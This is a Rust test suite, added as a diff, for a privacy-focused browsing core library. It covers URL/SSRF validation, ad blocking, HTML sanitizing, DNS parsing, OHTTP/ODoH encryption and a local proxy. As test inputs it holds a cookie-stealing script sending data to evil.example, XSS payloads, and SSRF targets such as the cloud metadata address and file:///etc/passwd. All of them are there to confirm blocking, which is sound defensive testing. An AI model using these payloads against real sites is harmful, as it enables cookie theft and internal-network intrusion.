@@ -1,0 +1,411 @@
+//! Comprehensive unit & negative security test suite for `mangan_core`.
+
+use std::io::{Read, Write};
+use std::net::{IpAddr, Ipv4Addr, Ipv6Addr, TcpListener, TcpStream};
+use std::sync::{Arc, RwLock};
+use std::thread;
+use std::time::Duration;
+
+use mangan_core::adblock_engine::ManganAdblockEngine;
+use mangan_core::airlock_sanitizer::sanitize_for_airlock;
+use mangan_core::dns_wire::{build_dns_query, parse_dns_response_ips, DNS_TYPE_A};
+use mangan_core::local_proxy::{LoopbackConnectProxy, UpstreamMode};
+use mangan_core::oblivious::{
+    decode_bhttp_response, encode_bhttp_request, encode_bhttp_response, odoh_decapsulate_response,
+    odoh_encapsulate_query, odoh_target_roundtrip, ohttp_decapsulate_response,
+    ohttp_encapsulate_request, ohttp_gateway_roundtrip, BhttpRequest, BhttpResponse,
+};
+use mangan_core::reranker::{rerank_results, RawSearchResult};
+use mangan_core::threat_hash::LocalThreatHashStore;
+use mangan_core::url_policy::{
+    approximate_registrable_domain, is_forbidden_ip, normalize_and_validate_url,
+};
+use mangan_core::zeroize_mem::{constant_time_sha256_eq, sha256_hex, wipe_string};
+use x25519_dalek::{PublicKey, StaticSecret};
+
+#[test]
+fn url_policy_upgrades_http_strips_trackers_and_blocks_ssrf_and_schemes() {
+    let ok = normalize_and_validate_url(
+        "http://example.co.jp/path?q=rust&utm_source=x&fbclid=123&gclid=abc",
+        true,
+    )
+    .expect("valid public URL must normalize");
+    assert_eq!(ok.normalized_url, "https://example.co.jp/path?q=rust");
+    assert!(ok.upgraded_from_http);
+    assert_eq!(ok.stripped_tracking_params, 3);
+    assert_eq!(ok.registrable_domain, "example.co.jp");
+    assert!(!ok.idn_homograph_warning);
+
+    // Punycode homograph warning flag
+    let idn = normalize_and_validate_url("https://xn--pple-43d.example.com/", false)
+        .expect("punycode URL normalizes with warning");
+    assert!(idn.idn_homograph_warning);
+
+    // Cleartext denied when upgrade disabled
+    assert!(normalize_and_validate_url("http://example.com/", false).is_err());
+    // Dangerous schemes denied
+    for bad in [
+        "javascript:alert(1)",
+        "file:///etc/passwd",
+        "content://io.github.sc8z35a.daytool.passcapsule/x",
+        "intent://scan/#Intent;scheme=zxing;end",
+        "data:text/html,<script>alert(1)</script>",
+        "https://user:pass@example.com/",
+        "https://example.com:8443/admin",
+        "https://localhost/api",
+        "https://printer.local/",
+        "https://127.0.0.1/",
+        "https://192.168.1.1/",
+        "https://10.0.0.1/",
+        "https://100.64.0.1/",
+        "https://169.254.169.254/latest/meta-data/",
+        "https://[::1]/",
+        "https://[fe80::1]/",
+        "https://[::ffff:127.0.0.1]/",
+    ] {
+        assert!(
+            normalize_and_validate_url(bad, true).is_err(),
+            "Expected blocked URL: {bad}"
+        );
+    }
+
+    assert!(is_forbidden_ip(IpAddr::V4(Ipv4Addr::new(100, 127, 255, 1))));
+    assert!(!is_forbidden_ip(IpAddr::V4(Ipv4Addr::new(1, 1, 1, 1))));
+    assert!(is_forbidden_ip(IpAddr::V6(
+        "::ffff:192.168.0.1".parse::<Ipv6Addr>().unwrap()
+    )));
+    assert_eq!(
+        approximate_registrable_domain("docs.sub.example.go.jp"),
+        "example.go.jp"
+    );
+}
+
+#[test]
+fn adblock_engine_blocks_trackers_and_allows_content_hosts() {
+    let engine = ManganAdblockEngine::new(Some("||custom-tracker.example^")).unwrap();
+    assert!(engine.rule_count() > 30);
+
+    let blocked = engine
+        .check_network(
+            "https://www.google-analytics.com/analytics.js",
+            "https://news.example.jp/",
+            "script",
+        )
+        .unwrap();
+    assert!(blocked.blocked);
+
+    let custom_blocked = engine
+        .check_network(
+            "https://sub.custom-tracker.example/pixel.gif",
+            "https://news.example.jp/",
+            "image",
+        )
+        .unwrap();
+    assert!(custom_blocked.blocked);
+
+    let allowed = engine
+        .check_network(
+            "https://doc.rust-lang.org/std/index.html",
+            "https://doc.rust-lang.org/",
+            "document",
+        )
+        .unwrap();
+    assert!(!allowed.blocked);
+}
+
+#[test]
+fn local_threat_hash_matches_offline_subdomains_and_exact_urls() {
+    let mut store = LocalThreatHashStore::new();
+    let added = store
+        .load_feed_lines(
+            "# threat feed\nhost:evil-phish.example\nurl:https://shared.example/bad/login\n",
+        )
+        .unwrap();
+    assert_eq!(added, 2);
+
+    assert!(store.check("malware.mangan.invalid", None).blocked);
+    assert!(store.check("login.evil-phish.example", None).blocked);
+    assert!(
+        store
+            .check("shared.example", Some("https://shared.example/bad/login"))
+            .blocked
+    );
+    assert!(
+        !store
+            .check("shared.example", Some("https://shared.example/safe/home"))
+            .blocked
+    );
+}
+
+#[test]
+fn airlock_sanitizer_strips_xss_scripts_iframes_and_tracking_pixels() {
+    let raw = r#"
+    <!doctype html>
+    <html>
+      <head>
+        <title>Rust Security &amp; Privacy Guide</title>
+        <script>fetch('https://evil.example/steal?c='+document.cookie)</script>
+        <style>body{background:url(https://tracker.example/css.png)}</style>
+      </head>
+      <body>
+        <h1>安全な検索記事</h1>
+        <p onclick="alert(1)">本文テキストです。</p>
+        <img src="https://tracker.example/pixel.gif" onerror="alert(2)">
+        <iframe src="https://ads.example/frame"></iframe>
+        <a href="javascript:alert(3)">evil</a>
+        <a href="https://docs.rs/ammonia?utm_source=ad">Ammonia Docs</a>
+        <a href="http://127.0.0.1/secret">local</a>
+      </body>
+    </html>
+    "#;
+    let doc = sanitize_for_airlock("https://blog.example.jp/post", raw).unwrap();
+    assert_eq!(doc.title, "Rust Security & Privacy Guide");
+    assert!(doc.stripped_img_or_script_hint);
+    assert!(!doc.sanitized_html.contains("<script"));
+    assert!(!doc.sanitized_html.contains("onerror"));
+    assert!(!doc.sanitized_html.contains("onclick"));
+    assert!(!doc.sanitized_html.contains("<iframe"));
+    assert!(!doc.sanitized_html.contains("<img"));
+    assert!(!doc.sanitized_html.contains("javascript:"));
+    assert!(doc.plain_text.contains("安全な検索記事"));
+    assert!(doc.plain_text.contains("本文テキストです。"));
+    // Only the clean public HTTPS link survives, with utm_source stripped
+    assert_eq!(doc.links.len(), 1);
+    assert_eq!(doc.links[0].url, "https://docs.rs/ammonia");
+}
+
+#[test]
+fn reranker_deduplicates_applies_ublacklist_and_boosts_official_docs() {
+    let raw = vec![
+        RawSearchResult {
+            title: "調べてみました！いかがでしたかまとめ".into(),
+            url: "https://spam-farm.example/matome/rust".into(),
+            snippet: "spam".into(),
+            engine: "brave".into(),
+            rank_index: 1,
+        },
+        RawSearchResult {
+            title: "Blocked Farm".into(),
+            url: "https://sub.blocked-site.example/page".into(),
+            snippet: "hidden".into(),
+            engine: "searxng".into(),
+            rank_index: 2,
+        },
+        RawSearchResult {
+            title: "Rust Docs".into(),
+            url: "https://docs.rs/adblock?utm_medium=cpc".into(),
+            snippet: "official".into(),
+            engine: "brave".into(),
+            rank_index: 3,
+        },
+        RawSearchResult {
+            title: "Rust Docs Duplicate".into(),
+            url: "https://docs.rs/adblock".into(),
+            snippet: "longer official documentation snippet".into(),
+            engine: "searxng".into(),
+            rank_index: 4,
+        },
+    ];
+    let rules = "*://*.blocked-site.example/*\n@*://docs.rs/*\n";
+    let summary = rerank_results(&raw, rules, true);
+    assert_eq!(summary.hidden_count, 1);
+    assert_eq!(summary.deduplicated_count, 1);
+    assert_eq!(summary.results.len(), 2);
+    assert_eq!(summary.results[0].url, "https://docs.rs/adblock");
+    assert!(summary.results[0].boosted);
+    assert_eq!(summary.results[0].sources.len(), 2);
+    assert!(summary.results[1].demoted);
+}
+
+#[test]
+fn dns_wire_builds_valid_query_and_rejects_compression_loops() {
+    let q = build_dns_query("example.com", DNS_TYPE_A).unwrap();
+    assert_eq!(&q[0..2], &[0x00, 0x00]); // QID=0 per RFC 8484 §4.1
+    assert_eq!(&q[2..4], &[0x01, 0x00]); // RD=1
+
+    // Valid DNS response containing A=93.184.216.34 with pointer compression (0xC0 0x0C)
+    let mut resp = q.clone();
+    resp[2] = 0x81;
+    resp[3] = 0x80; // QR=1, RD=1, RA=1, NOERROR
+    resp[7] = 0x01; // ANCOUNT=1
+    resp.extend_from_slice(&[
+        0xc0, 0x0c, // name pointer to offset 12
+        0x00, 0x01, // TYPE A
+        0x00, 0x01, // CLASS IN
+        0x00, 0x00, 0x00, 0x3c, // TTL 60
+        0x00, 0x04, // RDLENGTH 4
+        93, 184, 216, 34,
+    ]);
+    let ips = parse_dns_response_ips(&resp).unwrap();
+    assert_eq!(ips, vec![IpAddr::V4(Ipv4Addr::new(93, 184, 216, 34))]);
+
+    // Malicious self-referential pointer loop at offset 12 -> 12
+    let loop_pkt = vec![
+        0x00, 0x00, 0x81, 0x80, 0x00, 0x01, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0xc0, 0x0c, 0x00,
+        0x01, 0x00, 0x01,
+    ];
+    assert!(parse_dns_response_ips(&loop_pkt).is_err());
+}
+
+#[test]
+fn ohttp_and_odoh_rfc_9180_9292_9230_9458_roundtrip_and_tamper_rejection() {
+    let sk_bytes = [0x42u8; 32];
+    let sk = StaticSecret::from(sk_bytes);
+    let pk = *PublicKey::from(&sk).as_bytes();
+
+    // 1. OHTTP (RFC 9458) + BHTTP (RFC 9292)
+    let req = BhttpRequest {
+        method: "GET".into(),
+        scheme: "https".into(),
+        authority: "api.search.brave.com".into(),
+        path: "/res/v1/web/search?q=privacy".into(),
+        headers: vec![("accept".into(), "application/json".into())],
+        body: Vec::new(),
+    };
+    let bhttp_req = encode_bhttp_request(&req).unwrap();
+    let (enc_req, client_state) = ohttp_encapsulate_request(7, &pk, &bhttp_req).unwrap();
+
+    let resp = BhttpResponse {
+        status: 200,
+        headers: vec![("content-type".into(), "application/json".into())],
+        body: br#"{"web":{"results":[]}}"#.to_vec(),
+    };
+    let bhttp_resp = encode_bhttp_response(&resp).unwrap();
+    let (dec_req, mut enc_resp) =
+        ohttp_gateway_roundtrip(7, &sk_bytes, &enc_req, &bhttp_resp).unwrap();
+    assert_eq!(dec_req, bhttp_req);
+
+    let dec_resp_bytes = ohttp_decapsulate_response(&client_state, &enc_resp).unwrap();
+    let parsed_resp = decode_bhttp_response(&dec_resp_bytes).unwrap();
+    assert_eq!(parsed_resp, resp);
+
+    // Tampered response must fail AEAD authentication
+    let last = enc_resp.len() - 1;
+    enc_resp[last] ^= 0x01;
+    assert!(ohttp_decapsulate_response(&client_state, &enc_resp).is_err());
+
+    // 2. ODoH (RFC 9230)
+    let dns_q = build_dns_query("startpage.com", DNS_TYPE_A).unwrap();
+    let (wire_q, odoh_state) = odoh_encapsulate_query(&[1, 2, 3, 4], &pk, &dns_q).unwrap();
+    let mock_dns_resp = vec![0x00, 0x00, 0x81, 0x80, 0, 0, 0, 0, 0, 0, 0, 0];
+    let (dec_dns_q, mut wire_r) =
+        odoh_target_roundtrip(&sk_bytes, &wire_q, &mock_dns_resp).unwrap();
+    assert_eq!(dec_dns_q, dns_q);
+    let dec_dns_r = odoh_decapsulate_response(&odoh_state, &wire_r).unwrap();
+    assert_eq!(dec_dns_r, mock_dns_resp);
+
+    // Tampered ODoH response must fail AEAD
+    let last_r = wire_r.len() - 1;
+    wire_r[last_r] ^= 0xff;
+    assert!(odoh_decapsulate_response(&odoh_state, &wire_r).is_err());
+}
+
+#[test]
+fn loopback_proxy_enforces_connect_443_only_adblock_ssrf_and_fail_closed() {
+    let adblock = Arc::new(RwLock::new(ManganAdblockEngine::new(None).unwrap()));
+    let threats = Arc::new(RwLock::new(LocalThreatHashStore::new()));
+    let mut proxy =
+        LoopbackConnectProxy::start(adblock, threats, UpstreamMode::FailClosed).unwrap();
+    let port = proxy.port();
+
+    fn send_raw(port: u16, req: &[u8]) -> String {
+        let mut s = TcpStream::connect(("127.0.0.1", port)).unwrap();
+        s.set_read_timeout(Some(Duration::from_secs(2))).unwrap();
+        s.write_all(req).unwrap();
+        let mut buf = [0u8; 512];
+        let n = s.read(&mut buf).unwrap_or(0);
+        String::from_utf8_lossy(&buf[..n]).to_string()
+    }
+
+    // 1. Cleartext HTTP GET must be rejected with 403
+    let r_clear = send_raw(
+        port,
+        b"GET http://example.com/ HTTP/1.1\r\nHost: example.com\r\n\r\n",
+    );
+    assert!(r_clear.contains("403 Forbidden"));
+
+    // 2. Non-443 CONNECT must be rejected with 403
+    let r_port = send_raw(
+        port,
+        b"CONNECT example.com:80 HTTP/1.1\r\nHost: example.com:80\r\n\r\n",
+    );
+    assert!(r_port.contains("403 Forbidden"));
+
+    // 3. Localhost / RFC1918 SSRF CONNECT must be rejected with 403
+    let r_ssrf = send_raw(
+        port,
+        b"CONNECT 127.0.0.1:443 HTTP/1.1\r\nHost: 127.0.0.1:443\r\n\r\n",
+    );
+    assert!(r_ssrf.contains("403 Forbidden"));
+
+    // 4. Known tracker domain must be blocked by adblock-rust
+    let r_ad = send_raw(
+        port,
+        b"CONNECT doubleclick.net:443 HTTP/1.1\r\nHost: doubleclick.net:443\r\n\r\n",
+    );
+    assert!(r_ad.contains("adblock_tracker"));
+
+    // 5. Known local threat hash domain must be blocked
+    let r_threat = send_raw(
+        port,
+        b"CONNECT malware.mangan.invalid:443 HTTP/1.1\r\nHost: malware.mangan.invalid:443\r\n\r\n",
+    );
+    assert!(r_threat.contains("local_threat_hash"));
+
+    // 6. Public allowed domain in FailClosed mode must return 503 (never fall back direct!)
+    let r_fc = send_raw(
+        port,
+        b"CONNECT example.com:443 HTTP/1.1\r\nHost: example.com:443\r\n\r\n",
+    );
+    assert!(r_fc.contains("503 Service Unavailable"));
+
+    // 7. Verify tunneling through mock upstream HTTP CONNECT proxy works end-to-end
+    let mock_upstream = TcpListener::bind("127.0.0.1:0").unwrap();
+    let up_port = mock_upstream.local_addr().unwrap().port();
+    let up_thread = thread::spawn(move || {
+        if let Ok((mut s, _)) = mock_upstream.accept() {
+            let mut req_buf = [0u8; 256];
+            let _ = s.read(&mut req_buf);
+            let _ = s.write_all(b"HTTP/1.1 200 Connection Established\r\n\r\n");
+            let mut ping = [0u8; 4];
+            if s.read_exact(&mut ping).is_ok() {
+                let _ = s.write_all(b"PONG");
+            }
+        }
+    });
+    proxy.set_upstream_mode(UpstreamMode::HttpConnectProxy {
+        host: "127.0.0.1".into(),
+        port: up_port,
+    });
+
+    let mut client = TcpStream::connect(("127.0.0.1", port)).unwrap();
+    client
+        .set_read_timeout(Some(Duration::from_secs(2)))
+        .unwrap();
+    client
+        .write_all(b"CONNECT example.com:443 HTTP/1.1\r\nHost: example.com:443\r\n\r\n")
+        .unwrap();
+    let mut hdr = [0u8; 64];
+    let n = client.read(&mut hdr).unwrap();
+    assert!(String::from_utf8_lossy(&hdr[..n]).contains("200 Connection Established"));
+    client.write_all(b"PING").unwrap();
+    let mut pong = [0u8; 4];
+    client.read_exact(&mut pong).unwrap();
+    assert_eq!(&pong, b"PONG");
+
+    drop(client);
+    let _ = up_thread.join();
+    proxy.stop();
+}
+
+#[test]
+fn zeroize_and_constant_time_digest_helpers_work() {
+    let mut secret = String::from("sensitive-search-query-secret");
+    wipe_string(&mut secret);
+    assert!(secret.is_empty());
+
+    let h1 = sha256_hex(b"daytool-ss-mangan");
+    assert_eq!(h1.len(), 64);
+    assert!(constant_time_sha256_eq(&h1, &h1.to_uppercase()));
+    assert!(!constant_time_sha256_eq(&h1, &"0".repeat(64)));
+}
